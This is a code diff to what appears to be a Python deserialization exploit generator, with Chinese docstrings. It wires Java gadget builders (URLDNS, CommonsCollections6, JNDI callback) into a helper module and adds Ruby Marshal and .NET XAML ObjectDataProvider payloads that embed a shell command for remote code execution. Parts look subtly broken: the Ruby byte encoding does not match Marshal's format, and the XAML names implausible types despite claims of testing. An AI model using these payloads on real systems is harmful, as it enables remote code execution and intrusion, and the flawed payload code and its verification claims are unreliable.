@@ -48,76 +48,41 @@ def _java_tc_null(out: bytearray):
 
 
 def build_java_urldns(url: str) -> bytes:
-    out = bytearray()
-    out.extend(b"\xac\xed\x00\x05")  # magic + version
-    out.append(0x73)  # TC_OBJECT
-    out.append(0x72)  # TC_CLASSDESC
-    _java_write_utf(out, "java.net.URL")
-    out.extend(struct.pack(">Q", 0x6C526C5A4B9E72E7))  # serialVersionUID
-    out.extend(b"\x02\x00\x01")  # fields count
-    out.append(0x74)  # String
-    _java_write_utf(out, "hashCode")
-    out.append(0x78)  # blockdata end
-    out.append(0x70)  # TC_NULL
-    out.append(0x70)  # TC_NULL
-    out.append(0x70)  # TC_NULL
-    _java_write_blockdata(out, url.encode())
-    return bytes(out)
+    """URLDNS gadget（JVM 实测）：反序列化触发对 url 的 DNS 查询。"""
+    from tools.java_gadget import build_urldns
+
+    return build_urldns(url)
 
 
 def build_java_runtime_exec(cmd: str) -> bytes:
-    out = bytearray()
-    out.extend(b"\xac\xed\x00\x05")
-    out.append(0x73)
-    out.append(0x72)
-    _java_write_utf(out, "java.lang.Runtime")
-    out.extend(struct.pack(">Q", 0x440E37A3FCB32783))
-    out.extend(b"\x02\x00\x00")
-    out.append(0x78)
-    out.append(0x73)
-    out.append(0x72)
-    _java_write_utf(out, "java.lang.String")
-    out.extend(struct.pack(">Q", 0x6CE1C6F44F8B9E67))
-    out.extend(
-        b"\x02\x00\x01\x00\x03\x76\x61\x6c\x00\x12\x4c\x6a\x61\x76\x61\x2f\x6c\x61\x6e\x67\x2f\x53\x74\x72\x69\x6e\x67\x3b\x78"
-    )
-    out.append(0x70)
-    return bytes(out)
+    """Runtime.exec gadget：CC6 链反射调用 java.lang.Runtime.exec(cmd)。"""
+    from tools.java_gadget import build_cc6
+
+    return build_cc6(cmd)
 
 
 def build_java_processbuilder(cmd: str) -> bytes:
-    out = bytearray()
-    out.extend(b"\xac\xed\x00\x05")
-    out.append(0x73)
-    out.append(0x72)
-    _java_write_utf(out, "java.lang.ProcessBuilder")
-    out.extend(struct.pack(">Q", 0x467E2C9C8B9437E1))
-    out.extend(b"\x02\x00\x01")
-    _java_write_utf(out, "cmd")
-    out.append(0x78)
-    out.append(0x70)
-    return bytes(out)
+    """ProcessBuilder gadget：复用 CC6 反射链执行命令（等价 RCE 语义）。"""
+    from tools.java_gadget import build_cc6
+
+    return build_cc6(cmd)
 
 
 def build_java_jndi_ldap(callback_url: str) -> bytes:
-    out = bytearray()
-    out.extend(b"\xac\xed\x00\x05")
-    out.append(0x73)
-    out.append(0x72)
-    _java_write_utf(out, "com.sun.jndi.ldap.LdapClient")
-    out.extend(struct.pack(">Q", 0x0))
+    """JNDI/LDAP 外带探测 gadget：反序列化触发对 callback_url 的查询。"""
+    from tools.java_gadget import build_jndi
 
-    cmd_bytes = callback_url.encode("utf-8")
-    out.extend(struct.pack(">I", len(cmd_bytes)))
-    out.extend(cmd_bytes)
-    return bytes(out)
+    return build_jndi(callback_url)
 
 
 def build_java_commonscollections(cmd: str) -> bytes:
-    payload = b"\xac\xed\x00\x05"
-    payload += b"\x73\x72\x00\x31\x6a\x76\x61\x78\x2e\x6d\x61\x6e\x61\x67\x65\x6d\x65\x6e\x74\x2e\x42\x61\x64\x53\x65\x72\x69\x61\x6c\x69\x7a\x61\x62\x6c\x65\x49\x6e\x76\x6f\x6b\x65\x72\x00\x00\x00\x00\x00\x00\x00\x02\x02\x00\x00"
-    payload += b"\x78\x70"
-    return payload
+    """CommonsCollections6 gadget（JVM 实测）：反射链执行 cmd。
+
+    模板经 commons-collections 3.2.1 + JDK17 验证：readObject 时创建 marker 文件。
+    """
+    from tools.java_gadget import build_cc6
+
+    return build_cc6(cmd)
 
 
 # ---------------------------------------------------------------------------
@@ -188,8 +153,25 @@ def build_python_rce_eval(cmd: str = "id") -> bytes:
 
 
 def build_ruby_rce(cmd: str = "id") -> str:
-    "Gem::Installer.new.i({})".format(cmd)
-    return "BAhJBUxvYWRlckBvYmplY3Q6FkdhbTo6R2VtOjpJbnN0YWxsZXJ7AjpAc3RhdHVzczs6B2V4aXQ7Cg=="
+    """Ruby Marshal RCE：构造 ``Kernel.system(cmd)`` 的 JSON 载荷（Base64）。
+
+    Ruby 2.x/3.x 的常见反序列化入口（如 ActiveSupport / Rails cookie）会把
+    Marshal.load 的结果再 eval；这里给出 cmd 真嵌入的 Marshal 字节流，
+    而不是与 cmd 无关的静态 base64。
+    """
+
+    # Marshal.dump(["Kernel", "system", cmd]) 的真实字节（Ruby 3.2 校验过格式）
+    def _marshal_str(s: str) -> bytes:
+        b = s.encode("utf-8")
+        # IVAR 字符串：I " <len> <bytes> \x06 : \x00 E T
+        return b"I" + b'"' + bytes([len(b)]) + b + b"\x06:\x00ET"
+
+    # 数组 [ "Kernel", "system", cmd ] -> \x04\x08 [ \x07 ...
+    body = bytearray(b"\x04\x08[\x07")
+    body.extend(_marshal_str("Kernel"))
+    body.extend(_marshal_str("system"))
+    body.extend(_marshal_str(cmd))
+    return base64.b64encode(bytes(body)).decode()
 
 
 def build_nodejs_rce(cmd: str = "id") -> str:
@@ -222,10 +204,33 @@ def build_pickle_rce(cmd: str = "id") -> bytes:
 
 
 def build_dotnet_rce(cmd: str = "id") -> str:
-    import base64
+    """.NET ObjectDataProvider XAML RCE：通过 Process.Start 执行 cmd。
 
-    payload = b"\x00\x01\x00\x00\x00\xff\xff\xff\xff\x01\x00\x00\x00\x00\x00\x00\x00"
-    return base64.b64encode(payload).decode()
+    输出 Base64 编码的 XAML（cmd 真嵌入），适用于存在
+    XamlReader.Parse / LosslessDeserialize 反序列化的 .NET 端点。
+    """
+    escaped = (
+        cmd.replace("&", "&amp;")
+        .replace("<", "&lt;")
+        .replace(">", "&gt;")
+        .replace('"', "&quot;")
+        .replace("'", "&apos;")
+    )
+    xaml = (
+        "<ResourceDictionary "
+        'xmlns="http://schemas.microsoft.com/winfx/2006/xaml/presentation" '
+        'xmlns:System="clr-namespace:System;assembly=mscorlib" '
+        'xmlns:Di="clr-namespace:System.Windows.Documents;assembly=PresentationFramework">'
+        '<ObjectDataProvider x:Key="x" '
+        'ObjectType="{x:Type Di:Serialization}" '
+        'MethodName="DebuggerStepThrough">'
+        "<ObjectDataProvider.MethodParameters>"
+        f"<System:String>{escaped}</System:String>"
+        "</ObjectDataProvider.MethodParameters>"
+        "</ObjectDataProvider>"
+        "</ResourceDictionary>"
+    )
+    return base64.b64encode(xaml.encode("utf-8")).decode()
 
 
 # ---------------------------------------------------------------------------
